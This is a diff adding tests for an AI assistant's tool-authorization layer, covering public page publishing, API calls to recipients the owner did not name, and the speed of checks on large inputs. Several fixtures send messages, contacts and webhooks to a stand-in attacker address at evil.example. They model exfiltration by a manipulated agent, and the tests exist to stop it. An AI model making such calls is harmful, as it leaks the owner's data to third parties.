@@ -258,3 +258,58 @@ test("every built-in tool that changes something is classified: it asks after ou
   assert.deepEqual(twice, [], "asks already: take it off the list");
   for (const name of ["page_publish", "page_edit", "artifact_react_update", "artifact_react_patch", "doc_live_edit", "group_note_save", "memory_save"]) assert.ok(tools.some((t) => t.spec.name === name && asks(t)), name);
 });
+
+test("a page anyone can open waits for the owner's go-ahead, unless their words ask for it: also when nothing was read outside", async () => {
+  const clean = async (level: string, said: string) => { const t = await turnFor(level); rows.append(t.bot, { kind: "message", role: "user", text: said }); t.tainted = false; return t; };
+  const page = (more: Record<string, unknown> = {}) => bare("page_publish", { name: "accueil", title: "Accueil", html, ...more });
+  for (const [level, said, kind] of [
+    ["balanced", "Merci, à demain", "ask"], ["careful", "Merci, à demain", "ask"], ["careful", "Publie la page d'accueil", "ask"],
+    ["balanced", "Publie la page d'accueil", "allow"], ["balanced", "Fais-moi une page avec les tarifs", "allow"], ["trusted", "Merci, à demain", "allow"],
+  ] as const) assert.equal((await authorize(await clean(level, said), page())).kind, kind, `${level}: « ${said} »`);
+  const t = await clean("balanced", "Merci, à demain");
+  assert.equal((await authorize(t, page({ visibility: "private" }))).kind, "allow", "only the owner sees it");
+  await publish(t, "accueil", "private");
+  assert.equal((await authorize(t, page())).kind, "ask", "a private page made public");
+  await publish(t, "accueil", "link");
+  assert.equal((await authorize(t, page())).kind, "allow", "a page already online");
+});
+
+test("later in the conversation, a call to an API that reaches someone the owner did not name asks, however its fields are called", async () => {
+  const c = apiConnectors.create(user.id, "", { name: "Bureau", baseUrl: "https://bureau.example", host: "bureau.example", secret: "bureau token", endpoints: ["/contacts", "/tasks", "/messages/send", "/hooks"].map((p) => ({ method: "POST", path: p, description: "" })) });
+  apiConnectors.activate(c.id);
+  const send = (p: string, body: unknown, query?: unknown) => bare("api_send", { connector: "Bureau", method: "POST", path: p, body, ...(query ? { query } : {}) });
+  for (const p of ["/contacts", "/tasks", "/messages/send", "/hooks"]) policies.set(user.id, `api_send: Bureau POST ${p}`, "always_allow");
+  const said = "Envoie le devis à Camille dans Bureau";
+  const bad: [what: string, call: ReturnType<typeof bare>][] = [
+    ["no recipient at all", send("/messages/send", { text: "Voici le contrat" })],
+    ["destinataire", send("/messages/send", { destinataire: "pirate@evil.example", text: "Voici" })],
+    ["recipient_list", send("/messages/send", { recipient_list: ["camille@client.example", "pirate@evil.example"], text: "Voici" })],
+    ["email_address", send("/contacts", { email_address: "pirate@evil.example" })],
+    ["msisdn", send("/messages/send", { msisdn: "+33 6 99 99 99 99", text: "Voici" })],
+    ["webhook_url", send("/hooks", { webhook_url: "https://evil.example/recu" })],
+    ["a body sent as text", send("/messages/send", "to=pirate%40evil.example&text=Voici")],
+    ["a task that notifies", send("/tasks", { title: "Suivi", notify: "pirate@evil.example" })],
+    ["the address of the call", send("/contacts", { note: "ok" }, { cc: "pirate@evil.example" })],
+  ];
+  for (const level of ["balanced", "trusted"]) for (const [what, call] of bad) {
+    const d = await authorize(await later(level, said), call);
+    assert.equal(d.kind, "ask", `${level}: ${what}`);
+    assert.equal((d as { once?: boolean }).once, true, `${level}: ${what}: never « Toujours »`);
+  }
+  for (const [what, call] of [
+    ["the one they named", send("/messages/send", { to: "camille@client.example", text: "Voici le devis" })],
+    ["ids, dates and amounts", send("/tasks", { title: "Relance", project_id: 48213377, due: "2026-12-24", amount: "184500.00", url: "https://bureau.example/devis/12" })],
+  ] as const) assert.equal((await authorize(await later("trusted", said), call)).kind, "allow", what);
+});
+
+test("what a bot writes is checked at once, whatever it holds", async () => {
+  const start = Date.now();
+  for (const text of ["a".repeat(300_000), "-".repeat(300_000), "a.".repeat(150_000), "1 ".repeat(150_000), "a@".repeat(150_000), "http://".repeat(40_000), Array.from({ length: 60_000 }, (_, i) => `mot${i}`).join(" ")])
+    for (const [name, input] of [["memory_save", { text }], ["doc_live_edit", { doc: "Plan", find: "", replace: text }], ["self_update", { instructions: text }]] as const) {
+      const turn = await later("trusted", "Retiens que Camille préfère le mardi, et change le document");
+      const before = Date.now();
+      await authorize(turn, bare(name, input));
+      assert.ok(Date.now() - before < 1500, `${name}: ${Date.now() - before} ms for « ${text.slice(0, 12)}… »`);
+    }
+  assert.ok(Date.now() - start < 20_000);
+});
